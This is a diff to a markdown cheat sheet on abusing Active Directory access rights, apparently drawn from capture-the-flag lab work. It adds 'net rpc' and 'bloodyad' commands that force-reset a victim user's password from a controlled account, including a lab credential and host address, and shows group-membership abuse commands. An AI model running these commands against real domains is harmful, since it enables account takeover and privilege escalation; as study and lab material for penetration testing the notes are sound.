@@ -18,6 +18,10 @@ Get-DomainObjectAcl -ResolveGUIDs -Identity "GPO Management" | ? {$_.SecurityIde
 ```
 ### ACE 
 **ForceChangePassword** - Change Password.    
+```
+net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser"%"WqSZAF6CysDQbGb3" -S "10.10.11.51"
+bloodyad --host ip -d domain -u username -p pwd set password victim 'NewPassw0rd!'
+```
 
 **GenericAll** - Change Password.
 
@@ -57,10 +61,7 @@ Add the user to the target group
 ```
 net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
 ```
-Change Existing user password
-```
-net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser"%"WqSZAF6CysDQbGb3" -S "10.10.11.51"
-```
+
 ### Abusing WriteOwner over User
 ```
 sudo timedatectl set-ntp off                                                                                          
